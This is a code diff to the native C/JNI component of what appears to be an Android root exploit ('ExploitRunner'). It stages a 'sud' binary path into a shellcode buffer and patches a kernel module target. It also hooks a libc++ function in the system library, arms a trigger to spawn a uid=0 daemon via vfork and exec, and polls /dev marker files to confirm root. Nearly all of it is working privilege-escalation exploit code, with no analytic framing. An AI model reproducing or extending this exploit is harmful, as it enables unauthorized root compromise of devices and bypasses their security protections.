@@ -660,6 +660,13 @@ static int createOrphanProcess(struct Reporter *reporter) {
 
 static int has_marker(const char *p) { return access(p, F_OK) == 0; }
 
+static int window_abort_requested(struct Reporter *reporter) {
+    if (!g_window_close) return 0;
+    REPORTLN("***ABORT***: foreground window closed; stopping before the next unsafe boundary");
+    REPORTLN("@phase native_window_aborted");
+    return 1;
+}
+
 static int sud_connect(void) {
     int fd = socket(AF_UNIX, SOCK_STREAM, 0);
     struct sockaddr_un a;
@@ -691,6 +698,7 @@ JNIEXPORT jint JNICALL
 Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused)),
                                                jobject reporter_obj,
                                                jstring koTargetPath,
+                                               jstring sudPath,
                                                jint encapPort, jint spi,
                                                jbyteArray aesCbcKey,
                                                jbyteArray hmacKey, jint icvLen,
@@ -727,7 +735,38 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     struct PatchRestore libcxx_r = {0};
 
     int rc = 3;
+    char sud_launcher[64] = {0};
+    const char *sud = (*env)->GetStringUTFChars(env, sudPath, NULL);
+    if (!sud) {
+        REPORTLN("staged sud path is unavailable");
+        goto done;
+    }
+    size_t sud_len = strlen(sud);
+    if (sud_len == 0 || sud_len >= sizeof(sud_launcher)) {
+        (*env)->ReleaseStringUTFChars(env, sudPath, sud);
+        REPORTLN("staged sud path exceeds the 64-byte shellcode buffer");
+        goto done;
+    }
+    memcpy(sud_launcher, sud, sud_len + 1);
+    (*env)->ReleaseStringUTFChars(env, sudPath, sud);
+    if (access(sud_launcher, X_OK) != 0) {
+        REPORTLN("staged sud is not executable: %s (%s)", sud_launcher, strerror(errno));
+        goto done;
+    }
+    if (window_abort_requested(reporter)) {
+        rc = 4;
+        goto done;
+    }
     if (patch_ko(reporter)) goto done;
+    if (window_abort_requested(reporter)) {
+        rc = 4;
+        goto done;
+    }
+    /* patch_ko has finished using the vendor target. Reuse its 64-byte
+     * in-payload buffer for the exact staged sud path, without growing it. */
+    memcpy(libcxx_ko_target, sud_launcher, sizeof(sud_launcher));
+    REPORTLN("* sud exec launcher validated: %s", sud_launcher);
+    REPORTLN("@phase native_sud_launcher");
     REPORTLN("@phase native_patch_libcxx");
     if (prepare_hook("/system/lib64/libc++.so",
                      "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
@@ -756,21 +795,33 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
      * unexpected state, not permission to arm a second trigger. */
     REPORTLN("@phase native_settle_pages");
     usleep(500000);
+    if (window_abort_requested(reporter)) {
+        rc = 4;
+        goto done;
+    }
     int early_df = has_marker("/dev/df");
     int early_hook = has_marker("/dev/dfH");
     int early_r0 = has_marker("/dev/dfr0");
     int early_r1 = has_marker("/dev/dfr1");
     int early_wb = has_marker("/dev/dfWB");
     int early_daemon = has_marker("/dev/dfm0");
+    int early_exec = has_marker("/dev/dfX0");
+    int early_exec_fail = has_marker("/dev/dfE1");
+    int early_rooted = has_marker("/dev/dfROOTED");
     if (early_df) REPORTLN("pre-arm marker: libc++ mutex exists");
     if (early_hook) REPORTLN("pre-arm marker: hook-fire marker exists");
     if (early_r0) REPORTLN("pre-arm marker: df_self insmod exit 0");
     if (early_r1) REPORTLN("pre-arm marker: df_self insmod NONZERO");
     if (early_wb) REPORTLN("pre-arm marker: zram writeback closed");
-    if (early_daemon) REPORTLN("pre-arm marker: root daemon serving");
-    REPORTLN("pre-arm markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d",
-             early_df, early_hook, early_r0, early_r1, early_wb, early_daemon);
-    if (early_df || early_hook || early_r0 || early_r1 || early_wb || early_daemon) {
+    if (early_daemon) REPORTLN("pre-arm marker: sud process marker exists");
+    if (early_exec) REPORTLN("pre-arm marker: sud exec marker exists");
+    if (early_exec_fail) REPORTLN("pre-arm marker: sud exec failure exists");
+    if (early_rooted) REPORTLN("pre-arm marker: root identity marker exists");
+    REPORTLN("pre-arm markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d x0=%d e1=%d rooted=%d",
+             early_df, early_hook, early_r0, early_r1, early_wb, early_daemon,
+             early_exec, early_exec_fail, early_rooted);
+    if (early_df || early_hook || early_r0 || early_r1 || early_wb || early_daemon
+            || early_exec || early_exec_fail || early_rooted) {
         REPORTLN("***ABORT***: exploit markers appeared before hook arming");
         rc = 3;
         goto done;
@@ -784,10 +835,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         goto done;
     }
     REPORTLN("@phase native_hook_armed");
+    if (window_abort_requested(reporter)) {
+        rc = 4;
+        goto done;
+    }
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
-    REPORTLN("* triggering uid=0 partial daemon (df_self skipped)...");
-    REPORTLN("@phase native_partial_trigger");
+    REPORTLN("* triggering vfork + exec sud route (df_self skipped)...");
+    REPORTLN("@phase native_sud_exec_trigger");
     createOrphanProcess(reporter);
 
     static const struct {
@@ -799,16 +854,19 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         int         need_fresh; /* accept only if mtime >= trigger time */
     } markers[] = {
         /* Check later-stage evidence first: a panic can arrive between two
-         * polls. Keep only markers emitted by this build's shellcode. */
-        { "/dev/dfm0", "sud daemon serving", "native_daemon_ready", 5, -1, 0 },
+         * polls. These markers come from this shellcode or the packaged sud. */
+        { "/dev/dfE1", "sud execve failed; inspecting dfws", "native_sud_exec_failed", 7, 3, 0 },
+        { "/dev/dfm0", "sud process started; socket and id still unproven", "native_sud_started", 6, -1, 0 },
+        { "/dev/dfX0", "sud child reached execve", "native_sud_exec", 3, -1, 0 },
         { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 2, -1, 0 },
         { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 1, -1, 0 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
     time_t t0 = time(NULL);
-    /* HZH4 partial route: df_self is deliberately not executed. dfm0 only
-     * completes the native wait; Java must still prove uid=0 with its probe. */
+    /* dfm0 comes from the packaged sud before bind. It only opens the
+     * Java verification window; socket + id must prove the actual privilege. */
     int saw_dfm0 = 0;
+    int failure_rc = 0;
     int durable_rank = 0;
 
     for (int elapsed = 0; elapsed < 30000;) {
@@ -831,14 +889,26 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 REPORTLN("@phase %s", markers[j].phase);
             }
             if (!strcmp(markers[j].path, "/dev/dfm0")) saw_dfm0 = 1;
-            if (markers[j].rc >= 0 && strcmp(markers[j].path, "/dev/dfm0")) {
-                rc = markers[j].rc;
-                goto done;
+            if (!strcmp(markers[j].path, "/dev/dfE1")) {
+                int fd = open("/dev/dfws", O_RDONLY);
+                int32_t status = 0;
+                ssize_t n = fd < 0 ? -1 : read(fd, &status, sizeof(status));
+                if (n == (ssize_t)sizeof(status))
+                    REPORTLN("sud execve return status: %d (negative errno)", (int)status);
+                else
+                    REPORTLN("sud execve status unavailable");
+                if (fd >= 0) close(fd);
             }
+            if (markers[j].rc >= 0 && strcmp(markers[j].path, "/dev/dfm0"))
+                failure_rc = markers[j].rc;
+        }
+        if (failure_rc) {
+            rc = failure_rc;
+            goto done;
         }
         if (saw_dfm0) {
             rc = 0;
-            REPORTLN("***DAEMON MARKER*** (dfm0; Java uid=0 probe required; no df_self/KernelSU)");
+            REPORTLN("***SUD PROCESS MARKER*** (dfm0; socket + id uid=0 still required)");
             if (!g_fast_mode) {
                 int sec;
                 for (sec = 0; sec < 300 && !g_window_close; sec++) {
@@ -851,6 +921,10 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 if (sec < 300 || g_window_close)
                     REPORTLN("window closed early (load done, %ds)\n", sec);
             }
+            goto done;
+        }
+        if (window_abort_requested(reporter)) {
+            rc = 4;
             goto done;
         }
         int poll_ms = elapsed < 250 ? 1 : 10;
